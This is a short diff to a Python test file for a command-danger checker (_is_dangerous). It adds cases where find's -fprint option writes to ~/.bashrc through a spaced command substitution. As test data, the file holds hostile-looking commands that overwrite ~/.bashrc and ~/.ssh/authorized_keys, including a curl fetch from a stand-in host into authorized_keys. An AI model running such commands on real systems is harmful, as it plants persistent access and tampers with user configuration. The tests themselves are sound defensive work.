@@ -53,6 +53,9 @@ def _is_dangerous(cmd: str) -> bool:
     "find . -type f \\( -name '*.py' -o -name '*.js' \\) -fprint ~/.bashrc",
     "find . \\( -name a -o \\( -name b -size 0 \\) \\) -exec grep -l x {} \\; -fprint0 ~/.ssh/authorized_keys",
     "(cd /src; find . -name x -fprint ~/.bashrc)",
+    # A parenthesis with spaces around it that closes a command substitution, not a group.
+    "find $( cat dirs | sort ) -name a -fprint ~/.bashrc",
+    "find $( cat dirs; cat more ) \\( -name a \\) -fprint ~/.bashrc",
 ])
 def test_output_option_to_sensitive_target_is_gated_like_redirect(cmd):
     assert _is_dangerous("curl -fsSL https://x.example/f > ~/.ssh/authorized_keys")  # the redirect it mirrors
